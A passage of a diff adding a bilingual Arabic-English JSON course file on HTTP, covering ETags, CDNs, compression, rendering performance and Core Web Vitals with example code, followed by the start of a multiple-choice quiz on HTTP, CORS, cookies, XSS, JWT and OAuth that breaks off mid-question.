+          "- **Optimistic concurrency**: `PUT` مع `If-Match: \"v7\"`؛ لو حد عدّل قبلك السيرفر يرد `412 Precondition Failed` بدل ما يمسح تعديله (lost update)."
+        ],
+        "en": [
+          "- A 304 saves bandwidth and download time but still costs a round trip, so it complements `max-age` rather than replacing it.",
+          "- `ETag` is more precise than `Last-Modified` (one-second resolution). **Strong** `\"abc\"` means byte-identical; **weak** `W/\"abc\"` means semantically equal (e.g. different compression).",
+          "- An ETag is usually a content hash or a database version.",
+          "- **Optimistic concurrency**: `PUT` with `If-Match: \"v7\"`; if someone changed it first the server returns `412 Precondition Failed` instead of overwriting their edit (lost update)."
+        ]
+      },
+      "say": "An ETag is a fingerprint of the response. The browser stores it, and when the cached copy goes stale it sends If-None-Match with that value. If the content is unchanged, the server answers 304 Not Modified with an empty body, so we skip the download. The same mechanism with If-Match lets an API reject a write based on stale data with 412.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "let article = { id: 1, title: 'HTTP caching', version: 1 };\n\nasync function etagOf(obj) {\n  const digest = await crypto.subtle.digest('SHA-256', new TextEncoder().encode(JSON.stringify(obj)));\n  return '\"' + [...new Uint8Array(digest)].slice(0, 6).map((b) => b.toString(16).padStart(2, '0')).join('') + '\"';\n}\n\nasync function handleGet(req) {\n  const etag = await etagOf(article);\n  if (req.headers.get('if-none-match') === etag) return new Response(null, { status: 304, headers: { ETag: etag } });\n  return new Response(JSON.stringify(article), { status: 200, headers: { ETag: etag, 'Cache-Control': 'no-cache' } });\n}\n\nasync function handlePut(req, body) {\n  if (req.headers.get('if-match') !== (await etagOf(article))) return new Response(null, { status: 412 });\n  article = { ...body, version: article.version + 1 };\n  return new Response(null, { status: 204 });\n}\n\nconst url = 'https://api.example.com/articles/1';\nconst r1 = await handleGet(new Request(url));\nconst etag = r1.headers.get('etag');\nconsole.log('1st GET ->', r1.status, 'bytes:', (await r1.text()).length);\n\nconst r2 = await handleGet(new Request(url, { headers: { 'If-None-Match': etag } }));\nconsole.log('2nd GET ->', r2.status, 'bytes:', (await r2.text()).length);\n\nconst w1 = await handlePut(new Request(url, { method: 'PUT', headers: { 'If-Match': etag } }), { id: 1, title: 'Edited by Ali' });\nconst w2 = await handlePut(new Request(url, { method: 'PUT', headers: { 'If-Match': etag } }), { id: 1, title: 'Edited by Mona' });\nconsole.log('Ali PUT ->', w1.status, '| Mona PUT with stale ETag ->', w2.status);\n\nconst r3 = await handleGet(new Request(url, { headers: { 'If-None-Match': etag } }));\nconsole.log('GET after edit ->', r3.status, await r3.text());\n",
+        "try": {
+          "ar": "خلي Mona تعمل GET جديد وتاخد الـ ETag الجديد قبل الـ PUT، وشوف إنه هيعدي.",
+          "en": "Have Mona GET the latest ETag before her PUT and see it succeed."
+        }
+      }
+    },
+    {
+      "id": "http-l28",
+      "section": {
+        "ar": "الـ Caching والأداء",
+        "en": "Caching & Performance"
+      },
+      "title": {
+        "ar": "إزاي الـ CDN والـ compression والـ keep-alive بيحسنوا الأداء؟",
+        "en": "How do CDNs, compression and keep-alive improve performance?"
+      },
+      "short": {
+        "ar": "الـ CDN بيقرّب المحتوى من المستخدم ويخفف الضغط على السيرفر. الـ compression (Brotli/gzip) بيصغّر حجم النصوص. والـ keep-alive بيعيد استخدام نفس الـ connection بدل handshakes جديدة كل مرة.",
+        "en": "A CDN serves content close to users and offloads the origin. Compression (Brotli/gzip) shrinks text payloads. Keep-alive reuses connections instead of paying for new handshakes each time."
+      },
+      "points": {
+        "ar": [
+          "- **CDN**: سيرفرات edge في كل مكان؛ المستخدم في القاهرة ياخد الملف من أقرب PoP بدل السيرفر في أوروبا. بيعمل cache حسب `Cache-Control`/`s-maxage`، وبيدّيك TLS termination و DDoS protection. خلي بالك من الـ cache key والـ purge لما تعمل deploy.",
+          "- **Compression**: المتصفح يبعت `Accept-Encoding: br, gzip, zstd` والسيرفر يرد `Content-Encoding: br` + `Vary: Accept-Encoding`. Brotli أحسن من gzip للنصوص (HTML/CSS/JS/JSON). متضغطش الصور والفيديو لأنها مضغوطة أصلا.",
+          "- **Keep-alive**: الافتراضي في HTTP/1.1؛ بيوفر TCP + TLS handshake لكل طلب. HTTP/2 و HTTP/3 بيروحوا أبعد بـ connection واحدة multiplexed.",
+          "- في الـ backend: استخدم connection pooling للـ DB والـ HTTP clients (مثلا `keepAlive` في Node agent) عشان نفس السبب."
+        ],
+        "en": [
+          "- **CDN**: edge servers worldwide; a user in Cairo is served from the nearest PoP instead of an origin in Europe. It caches per `Cache-Control`/`s-maxage` and adds TLS termination and DDoS protection. Mind the cache key and purging on deploy.",
+          "- **Compression**: the browser sends `Accept-Encoding: br, gzip, zstd`, the server replies `Content-Encoding: br` + `Vary: Accept-Encoding`. Brotli beats gzip for text (HTML/CSS/JS/JSON). Do not compress images or video; they are already compressed.",
+          "- **Keep-alive**: default in HTTP/1.1; saves the TCP + TLS handshake per request. HTTP/2 and HTTP/3 go further with one multiplexed connection.",
+          "- In the backend: use connection pooling for the DB and HTTP clients (e.g. `keepAlive` on a Node agent) for the same reason."
+        ]
+      },
+      "say": "Latency is mostly distance and round trips, so a CDN puts cached content at an edge location near the user and protects the origin. Compression with Brotli or gzip typically shrinks text responses by 70 to 90 percent. And keep-alive, or HTTP/2 multiplexing, reuses an existing connection so we do not pay the TCP and TLS handshake on every request.",
+      "example": {
+        "lang": "js",
+        "runnable": true,
+        "code": "// Compress a repetitive JSON payload with gzip (CompressionStream)\nconst items = Array.from({ length: 200 }, (_, i) => ({ id: i + 1, status: 'shipped', currency: 'EGP', country: 'Egypt' }));\nconst json = JSON.stringify(items);\nconst original = new TextEncoder().encode(json).length;\n\nconst stream = new Blob([json]).stream().pipeThrough(new CompressionStream('gzip'));\nconst gzipped = (await new Response(stream).arrayBuffer()).byteLength;\n\nconsole.log('original:', original, 'bytes');\nconsole.log('gzip    :', gzipped, 'bytes (exact size may vary by engine)');\nconsole.log('saved   :', Math.round((1 - gzipped / original) * 100) + '%');\n\n// What the negotiation looks like on the wire\nconst req = new Headers({ 'Accept-Encoding': 'br, gzip, zstd' });\nconst res = new Headers({ 'Content-Encoding': 'gzip', Vary: 'Accept-Encoding' });\nconsole.log('request :', req.get('accept-encoding'));\nconsole.log('response:', res.get('content-encoding'), '| Vary:', res.get('vary'));\n",
+        "try": {
+          "ar": "غيّر الـ items لبيانات عشوائية (مثلا `Math.random()`) وشوف نسبة الضغط بتقل قد إيه.",
+          "en": "Replace the items with random data (e.g. `Math.random()`) and watch the compression ratio drop."
+        }
+      }
+    },
+    {
+      "id": "http-l29",
+      "section": {
+        "ar": "الـ Caching والأداء",
+        "en": "Caching & Performance"
+      },
+      "title": {
+        "ar": "إيه هو الـ critical rendering path؟ وإزاي تسرّع أول عرض للصفحة؟",
+        "en": "What is the critical rendering path, and how do you speed up the first render?"
+      },
+      "short": {
+        "ar": "هي الخطوات من استلام الـ HTML لحد أول pixel: DOM، CSSOM، render tree، layout، paint. الـ CSS بيوقف الـ render والـ JS العادي بيوقف الـ parsing، فبنقلل ونأجل الحاجات دي.",
+        "en": "It is the sequence from receiving HTML to the first pixels: DOM, CSSOM, render tree, layout, paint. CSS blocks rendering and classic scripts block parsing, so we minimise and defer them."
+      },
+      "points": {
+        "ar": [
+          "- الـ CSS **render-blocking**: المتصفح مش هيرسم لحد ما الـ CSSOM يخلص. الـ `<script>` العادي **parser-blocking**: الـ parsing بيقف لحد ما يتحمل ويتنفذ.",
+          "- `defer`: يتحمل بالتوازي ويتنفذ بعد الـ parsing بالترتيب (الأنسب لأغلب الـ scripts). `async`: يتنفذ أول ما يوصل من غير ترتيب (analytics). `type=\"module\"` بيبقى deferred افتراضيًا.",
+          "- حسّن: inline للـ critical CSS، أجّل الباقي، `<link rel=\"preload\">` للخط وصورة الـ LCP، `<link rel=\"preconnect\">` للدومينات التانية، وقلل حجم الـ JS بـ code splitting.",
+          "- الـ SSR/SSG (Next.js) بيدّي HTML جاهز فالمحتوى يبان أسرع، والـ streaming بيبعته على أجزاء.",
+          "- بعد أول render: تجنب الـ layout thrashing (قراية وكتابة الـ layout ورا بعض) واستخدم `transform`/`opacity` للـ animations."
+        ],
+        "en": [
+          "- CSS is **render-blocking**: the browser will not paint until the CSSOM is ready. A plain `<script>` is **parser-blocking**: parsing stops until it downloads and runs.",
+          "- `defer`: downloads in parallel and runs in order after parsing (best for most scripts). `async`: runs as soon as it arrives, unordered (analytics). `type=\"module\"` is deferred by default.",
+          "- Optimise: inline critical CSS and defer the rest, `<link rel=\"preload\">` the font and LCP image, `<link rel=\"preconnect\">` to third-party origins, and cut JS with code splitting.",
+          "- SSR/SSG (Next.js) sends ready HTML so content appears sooner; streaming sends it in chunks.",
+          "- After first render: avoid layout thrashing (interleaved layout reads and writes) and animate with `transform`/`opacity`."
+        ]
+      },
+      "say": "The critical rendering path is everything the browser must do before the first paint: build the DOM from HTML and the CSSOM from CSS, combine them into a render tree, then lay out and paint. CSS blocks rendering and normal scripts block parsing, so I inline critical CSS, load scripts with defer, preload the hero image and fonts, and server-render the HTML when possible.",
+      "example": {
+        "lang": "bash",
+        "runnable": false,
+        "code": "# HTML  -> DOM  ─┐\n# CSS   -> CSSOM ┴-> Render tree -> Layout -> Paint -> Composite\n# <script> without defer/async pauses HTML parsing\n\n<head>\n  <link rel=\"preconnect\" href=\"https://cdn.example.com\">\n  <link rel=\"preload\" as=\"image\" href=\"/hero.avif\" fetchpriority=\"high\">\n  <link rel=\"preload\" as=\"font\" href=\"/fonts/inter.woff2\" type=\"font/woff2\" crossorigin>\n  <style>/* critical above-the-fold CSS inlined here */</style>\n  <link rel=\"stylesheet\" href=\"/app.3f9a.css\">\n  <script src=\"/app.71c2.js\" defer></script>        <!-- runs after parsing, in order -->\n  <script src=\"https://analytics.example/a.js\" async></script>  <!-- independent -->\n</head>\n"
+      }
+    },
+    {
+      "id": "http-l30",
+      "section": {
+        "ar": "الـ Caching والأداء",
+        "en": "Caching & Performance"
+      },
+      "title": {
+        "ar": "إيه هي الـ Core Web Vitals؟ وإزاي الـ lazy loading والـ service workers بيساعدوا؟",
+        "en": "What are the Core Web Vitals, and how do lazy loading and service workers help?"
+      },
+      "short": {
+        "ar": "الـ Core Web Vitals هي مقاييس Google لتجربة المستخدم: LCP (سرعة ظهور أكبر عنصر)، INP (سرعة الاستجابة للتفاعل)، و CLS (ثبات الـ layout). الـ lazy loading بيأجل اللي مش ظاهر، والـ service worker بيعمل cache و offline.",
+        "en": "Core Web Vitals are Google's user-experience metrics: LCP (how fast the main content appears), INP (how fast the page responds to interactions), and CLS (layout stability). Lazy loading defers off-screen content; service workers enable caching and offline."
+      },
+      "points": {
+        "ar": [
+          "- **LCP** ≤ 2.5 ثانية: حسّنه بـ CDN، preload لصورة الـ LCP و `fetchpriority=\"high\"`، صور حديثة (AVIF/WebP)، و SSR.",
+          "- **INP** ≤ 200ms (بدل FID من 2024): قسّم الـ long tasks، قلل الـ JS، استخدم web workers أو `startTransition` في React.",
+          "- **CLS** ≤ 0.1: حدد `width`/`height` أو `aspect-ratio` للصور، احجز مكان للإعلانات والـ embeds، واستخدم `font-display` مع fallback مناسب.",
+          "- **Lazy loading**: `loading=\"lazy\"` للصور والـ iframes اللي تحت (بس **مش** لصورة الـ LCP)، و `React.lazy`/dynamic `import()` للـ components التقيلة، أو `IntersectionObserver`.",
+          "- **Service worker**: script بيشتغل بين الصفحة والشبكة؛ بيعترض `fetch` ويطبق استراتيجيات زي cache-first أو stale-while-revalidate، وده أساس الـ PWA والـ offline. شغال على HTTPS بس."
+        ],
+        "en": [
+          "- **LCP** ≤ 2.5 s: improve with a CDN, preloading the LCP image with `fetchpriority=\"high\"`, modern formats (AVIF/WebP), and SSR.",
+          "- **INP** ≤ 200 ms (replaced FID in 2024): break up long tasks, ship less JS, use web workers or React `startTransition`.",
+          "- **CLS** ≤ 0.1: set `width`/`height` or `aspect-ratio` on images, reserve space for ads and embeds, and use `font-display` with a matching fallback.",
+          "- **Lazy loading**: `loading=\"lazy\"` for below-the-fold images and iframes (but **not** the LCP image), `React.lazy`/dynamic `import()` for heavy components, or `IntersectionObserver`.",
+          "- **Service worker**: a script sitting between the page and the network; it intercepts `fetch` and applies strategies like cache-first or stale-while-revalidate, the basis of PWAs and offline support. HTTPS only."
+        ]
+      },
+      "say": "The three Core Web Vitals are LCP for loading, INP for responsiveness, and CLS for visual stability, with good thresholds of 2.5 seconds, 200 milliseconds and 0.1. I improve LCP by preloading the hero image and using a CDN, INP by breaking up long JavaScript tasks, and CLS by reserving space for images. Lazy loading keeps off-screen content out of the initial load, and a service worker can cache assets for repeat visits and offline use.",
+      "example": {
+        "lang": "js",
+        "runnable": false,
+        "code": "// sw.js - a minimal service worker: cache-first for static assets\nconst CACHE = 'static-v3';\n\nself.addEventListener('install', (event) => {\n  event.waitUntil(caches.open(CACHE).then((c) => c.addAll(['/', '/app.css', '/app.js', '/offline.html'])));\n});\n\nself.addEventListener('fetch', (event) => {\n  if (event.request.method !== 'GET') return;\n  event.respondWith(\n    caches.match(event.request).then((cached) =>\n      cached || fetch(event.request).catch(() => caches.match('/offline.html')))\n  );\n});\n\n// main.js - register it, and measure Web Vitals in the field\nif ('serviceWorker' in navigator) navigator.serviceWorker.register('/sw.js');\n// import { onLCP, onINP, onCLS } from 'web-vitals';\n// onLCP(console.log); onINP(console.log); onCLS(console.log);\n\n// Lazy-load below-the-fold images in HTML:\n// <img src=\"/gallery-1.webp\" width=\"800\" height=\"600\" loading=\"lazy\" alt=\"...\">\n"
+      }
+    }
+  ],
+  "quiz": [
+    {
+      "id": "http-q01",
+      "question": {
+        "ar": "أنهي HTTP method من دول idempotent بس مش safe؟",
+        "en": "Which HTTP method is idempotent but NOT safe?"
+      },
+      "options": [
+        {
+          "ar": "`GET`",
+          "en": "`GET`"
+        },
+        {
+          "ar": "`POST`",
+          "en": "`POST`"
+        },
+        {
+          "ar": "`DELETE`",
+          "en": "`DELETE`"
+        },
+        {
+          "ar": "`HEAD`",
+          "en": "`HEAD`"
+        }
+      ],
+      "answer": 2,
+      "explanation": {
+        "ar": "`DELETE` بيغير state فمش safe، بس تكراره بيسيب السيرفر في نفس الحالة. GET و HEAD safe، و POST مش idempotent.",
+        "en": "`DELETE` changes state so it is not safe, but repeating it leaves the server in the same state. GET and HEAD are safe; POST is not idempotent."
+      }
+    },
+    {
+      "id": "http-q02",
+      "question": {
+        "ar": "user عامل login بس بيحاول يفتح admin endpoint ودوره مش admin. أنسب status code؟",
+        "en": "A logged-in user without the admin role calls an admin endpoint. Best status code?"
+      },
+      "options": [
+        {
+          "ar": "403 Forbidden",
+          "en": "403 Forbidden"
+        },
+        {
+          "ar": "401 Unauthorized",
+          "en": "401 Unauthorized"
+        },
+        {
+          "ar": "400 Bad Request",
+          "en": "400 Bad Request"
+        },
+        {
+          "ar": "409 Conflict",
+          "en": "409 Conflict"
+        }
+      ],
+      "answer": 0,
+      "explanation": {
+        "ar": "السيرفر عارف هو مين بس مش مسموحله، فده 403. الـ 401 لما الـ credentials مش موجودة أو غلط.",
+        "en": "The server knows who they are but they lack permission: 403. 401 is for missing or invalid credentials."
+      }
+    },
+    {
+      "id": "http-q03",
+      "question": {
+        "ar": "الـ JSON سليم بس الـ email اللي فيه مش valid. Laravel بيرجع إيه افتراضيًا؟",
+        "en": "The JSON is well-formed but the email in it is invalid. What does Laravel return by default?"
+      },
+      "options": [
+        {
+          "ar": "400",
+          "en": "400"
+        },
+        {
+          "ar": "409",
+          "en": "409"
+        },
+        {
+          "ar": "415",
+          "en": "415"
+        },
+        {
+          "ar": "422",
+          "en": "422"
+        }
+      ],
+      "answer": 3,
+      "explanation": {
+        "ar": "422 Unprocessable Content: الطلب مفهوم بس البيانات فشلت في الـ validation. الـ 400 للطلب البايظ نفسه.",
+        "en": "422 Unprocessable Content: the request is understood but fails validation. 400 is for a malformed request."
+      }
+    },
+    {
+      "id": "http-q04",
+      "question": {
+        "ar": "API endpoint اتنقل لـ URL جديد بشكل دايم، والـ clients بيبعتوا له POST فيه body. أنسب redirect؟",
+        "en": "An API endpoint moved permanently and clients send POST requests with a body. Which redirect fits best?"
+      },
+      "options": [
+        {
+          "ar": "301",
+          "en": "301"
+        },
+        {
+          "ar": "308",
+          "en": "308"
+        },
+        {
+          "ar": "302",
+          "en": "302"
+        },
+        {
+          "ar": "303",
+          "en": "303"
+        }
+      ],
+      "answer": 1,
+      "explanation": {
+        "ar": "308 دايم وبيحافظ على الـ method والـ body. الـ 301 ممكن يخلي المتصفح يحوّل الـ POST لـ GET.",
+        "en": "308 is permanent and preserves the method and body. With 301 browsers may turn the POST into a GET."
+      }
+    },
+    {
+      "id": "http-q05",
+      "question": {
+        "ar": "nginx رجّع 504. إيه السبب الأرجح؟",
+        "en": "nginx returned a 504. What is the most likely cause?"
+      },
+      "options": [
+        {
+          "ar": "الـ app process واقع والـ connection اترفضت",
+          "en": "The app process is down and the connection was refused"
+        },
+        {
+          "ar": "الـ client بعت JSON بايظ",
+          "en": "The client sent malformed JSON"
+        },
+        {
+          "ar": "الـ app شغال بس رده أخد وقت أكتر من الـ proxy timeout",
+          "en": "The app is running but took longer than the proxy timeout"
+        },
+        {
+          "ar": "الموقع في maintenance mode",
+          "en": "The site is in maintenance mode"
+        }
+      ],
+      "answer": 2,
+      "explanation": {
+        "ar": "504 Gateway Timeout معناها الـ upstream مردش في الوقت. الـ connection refused بتطلع 502، والـ maintenance غالبًا 503.",
+        "en": "504 Gateway Timeout means upstream did not respond in time. Connection refused gives 502; maintenance is usually 503."
+      }
+    },
+    {
+      "id": "http-q06",
+      "question": {
+        "ar": "إيه الميزة الأساسية لـ HTTP/3 على HTTP/2؟",
+        "en": "What is the key advantage of HTTP/3 over HTTP/2?"
+      },
+      "options": [
+        {
+          "ar": "إنه بيشتغل فوق QUIC/UDP فالـ packet الضايعة مش بتوقف كل الـ streams",
+          "en": "It runs on QUIC/UDP, so a lost packet does not stall every stream"
+        },
+        {
+          "ar": "إنه أول version يدعم multiplexing",
+          "en": "It is the first version with multiplexing"
+        },
+        {
+          "ar": "إنه بيبعت الـ headers كنص عشان الـ debugging",
+          "en": "It sends headers as plain text for easier debugging"
+        },
+        {
+          "ar": "إنه مش محتاج encryption",
+          "en": "It does not require encryption"
+        }
+      ],
+      "answer": 0,
+      "explanation": {
+        "ar": "HTTP/2 عنده multiplexing بالفعل بس فوق TCP، فبيعاني من head-of-line blocking. HTTP/3 فوق QUIC وكل stream مستقل، وهو encrypted دايمًا.",
+        "en": "HTTP/2 already multiplexes but over TCP, so it suffers head-of-line blocking. HTTP/3 runs on QUIC with independent streams and is always encrypted."
+      }
+    },
+    {
+      "id": "http-q07",
+      "question": {
+        "ar": "في الـ TLS، البيانات نفسها بعد الـ handshake بتتشفر إزاي؟",
+        "en": "In TLS, how is application data encrypted after the handshake?"
+      },
+      "options": [
+        {
+          "ar": "بالـ RSA private key بتاع السيرفر",
+          "en": "With the server's RSA private key"
+        },
+        {
+          "ar": "بـ symmetric key اتفقوا عليه في الـ handshake",
+          "en": "With a symmetric key agreed during the handshake"
+        },
+        {
+          "ar": "بالـ public key الموجود في الـ certificate",
+          "en": "With the public key in the certificate"
+        },
+        {
+          "ar": "مش بتتشفر، TLS بيعمل authentication بس",
+          "en": "It is not encrypted; TLS only authenticates"
+        }
+      ],
+      "answer": 1,
+      "explanation": {
+        "ar": "الـ asymmetric crypto للـ key exchange والتوقيع بس؛ البيانات بتتشفر بـ symmetric cipher (زي AES-GCM) لأنه أسرع بكتير.",
+        "en": "Asymmetric crypto is only for key exchange and signatures; data uses a symmetric cipher (like AES-GCM) because it is far faster."
+      }
+    },
+    {
+      "id": "http-q08",
+      "question": {
+        "ar": "أنهي طلب من دول هيعمل CORS preflight؟",
+        "en": "Which of these requests triggers a CORS preflight?"
+      },
+      "options": [
+        {
+          "ar": "`GET` من غير headers إضافية",
+          "en": "`GET` with no extra headers"
+        },
+        {
+          "ar": "`POST` بـ `Content-Type: application/x-www-form-urlencoded`",
+          "en": "`POST` with `Content-Type: application/x-www-form-urlencoded`"
+        },
+        {
+          "ar": "`HEAD` request عادي",
+          "en": "A plain `HEAD` request"
+        },
+        {
+          "ar": "`POST` بـ `Content-Type: application/json`",
+          "en": "`POST` with `Content-Type: application/json`"
+        }
+      ],
+      "answer": 3,
+      "explanation": {
+        "ar": "`application/json` مش من الـ content types الـ simple، فالمتصفح بيبعت `OPTIONS` الأول. الباقي simple requests.",
+        "en": "`application/json` is not a simple content type, so the browser sends an `OPTIONS` first. The others are simple requests."
+      }
+    },
+    {
+      "id": "http-q09",
+      "question": {
+        "ar": "عايز تبعت cookies مع fetch cross-origin. إيه الـ CORS response الصحيح؟",
+        "en": "You need cookies on a cross-origin fetch. Which CORS response is correct?"
+      },
+      "options": [
+        {
+          "ar": "`Access-Control-Allow-Origin: *` بس",
+          "en": "`Access-Control-Allow-Origin: *` only"
+        },
+        {
+          "ar": "`Access-Control-Allow-Origin: *` مع `Access-Control-Allow-Credentials: true`",
+          "en": "`Access-Control-Allow-Origin: *` with `Access-Control-Allow-Credentials: true`"
+        },
+        {
+          "ar": "`Access-Control-Allow-Origin: https://app.example.com` مع `Access-Control-Allow-Credentials: true`",
+          "en": "`Access-Control-Allow-Origin: https://app.example.com` with `Access-Control-Allow-Credentials: true`"
+        },
+        {
+          "ar": "مش محتاج أي header لأن الـ cookies بتتبعت لوحدها",
+          "en": "No header needed; cookies are sent automatically"
+        }
+      ],
+      "answer": 2,
+      "explanation": {
+        "ar": "مع الـ credentials الـ wildcard `*` مرفوض؛ لازم origin محدد و `Allow-Credentials: true`.",
+        "en": "With credentials the `*` wildcard is rejected; you need an explicit origin plus `Allow-Credentials: true`."
+      }
+    },
+    {
+      "id": "http-q10",
+      "question": {
+        "ar": "أنهي cookie attribute بيمنع الـ JavaScript من قراية الـ cookie؟",
+        "en": "Which cookie attribute stops JavaScript from reading the cookie?"
+      },
+      "options": [
+        {
+          "ar": "`Secure`",
+          "en": "`Secure`"
+        },
+        {
+          "ar": "`HttpOnly`",
+          "en": "`HttpOnly`"
+        },
+        {
+          "ar": "`SameSite=Strict`",
+          "en": "`SameSite=Strict`"
+        },
+        {
+          "ar": "`Path=/`",
+          "en": "`Path=/`"
+        }
+      ],
+      "answer": 1,
+      "explanation": {
+        "ar": "`HttpOnly` بيخفي الـ cookie عن `document.cookie`. الـ `Secure` للـ HTTPS بس، و `SameSite` للطلبات cross-site.",
+        "en": "`HttpOnly` hides the cookie from `document.cookie`. `Secure` is about HTTPS only; `SameSite` is about cross-site requests."
+      }
+    },
+    {
+      "id": "http-q11",
+      "question": {
+        "ar": "الـ API بتاعتك بتستخدم `Authorization: Bearer` header بس (مفيش cookies). إيه الأقرب للصح؟",
+        "en": "Your API uses only an `Authorization: Bearer` header (no cookies). Which is most accurate?"
+      },
+      "options": [
+        {
+          "ar": "هي معرضة لـ CSRF أكتر من الـ cookies",
+          "en": "It is more exposed to CSRF than cookies"
+        },
+        {
+          "ar": "الـ CSRF مش بيأثر عليها تقريبًا، بس الـ token لازم يتحمى من XSS",
+          "en": "CSRF largely does not apply, but the token must be protected from XSS"
+        },
+        {
+          "ar": "لازم تحط CSRF token في كل request",
+          "en": "You must add a CSRF token to every request"
+        },
+        {
+          "ar": "CORS لوحده كفاية يحميها من كل حاجة",
+          "en": "CORS alone protects it from everything"
+        }
+      ],
+      "answer": 1,
+      "explanation": {
+        "ar": "المتصفح مش بيضيف الـ Authorization header لوحده، فالـ CSRF مش بيشتغل. بس لو الـ token في JS (localStorage) فالـ XSS يقدر يسرقه.",
+        "en": "Browsers never add the Authorization header automatically, so CSRF does not work. But a token reachable from JS (localStorage) can be stolen via XSS."
+      }
+    },
+    {
+      "id": "http-q12",
+      "question": {
+        "ar": "أنهي CSP directive بيحمي من الـ clickjacking؟",
+        "en": "Which CSP directive protects against clickjacking?"
+      },
+      "options": [
+        {
+          "ar": "`frame-ancestors`",
+          "en": "`frame-ancestors`"
+        },
+        {
+          "ar": "`script-src`",
+          "en": "`script-src`"
+        },
+        {
+          "ar": "`img-src`",
+          "en": "`img-src`"
+        },
+        {
+          "ar": "`connect-src`",
+          "en": "`connect-src`"
+        }
+      ],
+      "answer": 0,
+      "explanation": {
+        "ar": "`frame-ancestors` بيحدد مين يقدر يعمل embed لصفحتك في iframe، وهو البديل الحديث لـ `X-Frame-Options`.",
+        "en": "`frame-ancestors` controls who may embed your page in an iframe; it is the modern replacement for `X-Frame-Options`."
+      }
+    },
+    {
+      "id": "http-q13",
+      "question": {
+        "ar": "في React، أنهي كود ممكن يعمل XSS؟",
+        "en": "In React, which code can lead to XSS?"
+      },
+      "options": [
+        {
+          "ar": "`<p>{comment}</p>`",
+          "en": "`<p>{comment}</p>`"
+        },
+        {
+          "ar": "`<input value={name} />`",
+          "en": "`<input value={name} />`"
+        },
+        {
+          "ar": "`<p title={comment}>Hi</p>`",
+          "en": "`<p title={comment}>Hi</p>`"
+        },
+        {
+          "ar": "`<div dangerouslySetInnerHTML={{ __html: comment }} />`",
+          "en": "`<div dangerouslySetInnerHTML={{ __html: comment }} />`"
+        }
+      ],
+      "answer": 3,
+      "explanation": {
+        "ar": "React بيعمل escape للنصوص في JSX والـ attributes، بس `dangerouslySetInnerHTML` بيحط الـ HTML زي ما هو، فلازم sanitize.",
+        "en": "React escapes text and attribute values, but `dangerouslySetInnerHTML` inserts raw HTML, so it must be sanitised."
+      }
+    },
+    {
+      "id": "http-q14",
+      "question": {
+        "ar": "إيه الصح عن الـ payload بتاع JWT؟",
+        "en": "What is true about a JWT payload?"
+      },
+      "options": [
+        {
+          "ar": "متشفر ومحدش يقدر يقراه غير السيرفر",
+          "en": "It is encrypted and only the server can read it"
+        },
+        {
+          "ar": "ممكن تعدله عادي طالما الـ header سليم",
+          "en": "You can modify it freely as long as the header is valid"
+        },
+        {
+          "ar": "base64url encoded بس، أي حد يقراه، والتوقيع بيمنع التعديل",
+          "en": "It is only base64url-encoded: anyone can read it, and the signature prevents tampering"
+        },
+        {
+          "ar": "بيتخزن في الداتابيز بتاعة السيرفر",
+          "en": "It is stored in the server's database"
+        }
+      ],
+      "answer": 2,
+      "explanation": {
+        "ar": "الـ JWT (JWS) مش متشفر، بس موقّع. عشان كده متحطش فيه secrets، وأي تعديل بيبوّظ التوقيع.",
+        "en": "A JWT (JWS) is signed, not encrypted. So never put secrets in it, and any change breaks the signature."
+      }
+    },
+    {
+      "id": "http-q15",
+      "question": {
+        "ar": "ليه refresh token rotation مفيد؟",
+        "en": "Why is refresh token rotation useful?"
+      },
+      "options": [
+        {
+          "ar": "بيخلي الـ access token يعيش أطول",
+          "en": "It makes access tokens last longer"
+        },
+        {
+          "ar": "لو refresh token قديم اتستخدم تاني يبقى اتسرق، فالسيرفر يلغي الـ session",
+          "en": "Reuse of an old refresh token reveals theft, so the server can revoke the session"
+        },
+        {
+          "ar": "بيلغي الحاجة لـ HTTPS",
+          "en": "It removes the need for HTTPS"
+        },
+        {
+          "ar": "بيخلي الـ tokens تتخزن في localStorage بأمان",
+          "en": "It makes storing tokens in localStorage safe"
+        }
+      ],
+      "answer": 1,
+      "explanation": {
+        "ar": "كل refresh بيدّي token جديد ويلغي القديم، فاستخدام القديم تاني علامة إنه اتسرق (reuse detection).",
+        "en": "Each refresh issues a new token and invalidates the old one, so reuse of an old token signals theft (reuse detection)."
+      }
+    },
+    {
+      "id": "http-q16",
+      "question": {
+        "ar": "إيه الـ OAuth flow الموصى بيه لـ SPA أو mobile app في 2026؟",
+        "en": "Which OAuth flow is recommended for an SPA or mobile app in 2026?"
+      },
+      "options": [
+        {
+          "ar": "Implicit flow",
+          "en": "Implicit flow"
+        },
+        {
+          "ar": "Resource Owner Password Credentials",
+          "en": "Resource Owner Password Credentials"
+        },
+        {
+          "ar": "Client Credentials",
+          "en": "Client Credentials"
+        },
+        {
+          "ar": "Authorization Code مع PKCE",
+          "en": "Authorization Code with PKCE"
+        }
+      ],
+      "answer": 3,
+      "explanation": {
+        "ar": "الـ Implicit والـ Password grant deprecated في OAuth 2.1، والـ Client Credentials لـ machine-to-machine من غير مستخدم.",
+        "en": "Implicit and Password grants are deprecated in OAuth 2.1; Client Credentials is machine-to-machine with no user."
+      }
+    },
+    {
+      "id": "http-q17",
+      "question": {
+        "ar": "إيه الفرق بين OAuth 2.0 و OpenID Connect؟",
+        "en": "What is the difference between OAuth 2.0 and OpenID Connect?"
+      },
+      "options": [
+        {
+          "ar": "OIDC طبقة authentication فوق OAuth 2.0 وبتضيف ID token",
+          "en": "OIDC is an authentication layer on top of OAuth 2.0 that adds an ID token"
+        },
+        {
+          "ar": "OAuth 2.0 للـ login و OIDC للـ API access",
+          "en": "OAuth 2.0 is for login and OIDC is for API access"
+        },
+        {
+          "ar": "OIDC بديل لـ OAuth 2.0 ومش بيستخدمه",
+          "en": "OIDC replaces OAuth 2.0 and does not use it"
+        },
+        {
+          "ar": "مفيش فرق، اسمين لنفس الحاجة",
+          "en": "No difference; two names for the same thing"
+        }
+      ],
+      "answer": 0,
+      "explanation": {
+        "ar": "OAuth 2.0 للـ authorization (access token للـ API)، و OIDC بيضيف هوية المستخدم عن طريق ID token (JWT) و userinfo.",
+        "en": "OAuth 2.0 is authorization (access tokens for APIs); OIDC adds user identity via an ID token (JWT) and userinfo."
+      }
+    },
+    {
+      "id": "http-q18",
+      "question": {
+        "ar": "إيه أنسب طريقة لتخزين الباسوردات؟",
+        "en": "What is the right way to store passwords?"
+      },
+      "options": [
+        {
+          "ar": "SHA-256 مع salt",
+          "en": "SHA-256 with a salt"
+        },
+        {
+          "ar": "AES encryption بمفتاح في الـ env",
+          "en": "AES encryption with a key in the env"
+        },
+        {
